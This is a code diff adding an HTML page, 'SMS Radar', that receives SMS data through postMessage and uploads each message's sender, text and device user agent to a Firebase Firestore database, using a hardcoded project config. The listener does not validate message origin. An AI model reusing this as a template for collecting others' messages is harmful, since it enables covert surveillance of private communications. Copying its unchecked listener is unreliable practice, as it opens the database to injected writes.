@@ -1,0 +1,69 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SMS Radar User</title>
+    <!-- Firebase Firestore SDKs -->
+    <script src="https://www.gstatic.com/firebasejs/9.22.0/firebase-app-compat.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/9.22.0/firebase-firestore-compat.js"></script>
+
+    <style>
+        body { font-family: sans-serif; background: #f0f2f5; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .container { text-align: center; background: white; padding: 20px; border-radius: 10px; box-shadow: 0 2px 5px rgba(0,0,0,0.1); }
+        h2 { color: #333; }
+        p { color: #666; }
+        .status { color: green; font-weight: bold; margin-top: 10px; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <h2>SMS Radar Active</h2>
+    <p>Monitoring SMS...</p>
+    <div id="status" class="status">Initializing...</div>
+</div>
+
+<script>
+    const firebaseConfig = {
+        apiKey: "AIzaSyAlvkJwXg7cj26K-RI9mmen13jk6daKBkM",
+        authDomain: "smsradar-8bf34.firebaseapp.com",
+        databaseURL: "https://smsradar-8bf34-default-rtdb.firebaseio.com",
+        projectId: "smsradar-8bf34",
+        storageBucket: "smsradar-8bf34.firebasestorage.app",
+        messagingSenderId: "718644520241",
+        appId: "1:718644520241:android:5f4364e9a8fff6d4e53c10"
+    };
+
+    firebase.initializeApp(firebaseConfig);
+    const db = firebase.firestore();
+
+    const statusEl = document.getElementById('status');
+    statusEl.innerText = "Listening for SMS...";
+
+    window.addEventListener('message', function(event) {
+        const smsData = event.data;
+        if (smsData && smsData.type === 'sms') {
+            saveToFirestore(smsData.address, smsData.body, smsData.date);
+        }
+    });
+
+    function saveToFirestore(address, body, date) {
+        db.collection('messages').add({
+            address: address || 'Unknown',
+            body: body || '',
+            timestamp: date || new Date().toISOString(),
+            createdAt: firebase.firestore.FieldValue.serverTimestamp(),
+            deviceInfo: navigator.userAgent
+        })
+        .then(() => {
+            statusEl.innerText = "Last SMS synced to Firestore.";
+        })
+        .catch((error) => {
+            statusEl.innerText = "Sync error: " + error.message;
+        });
+    }
+</script>
+
+</body>
+</html>
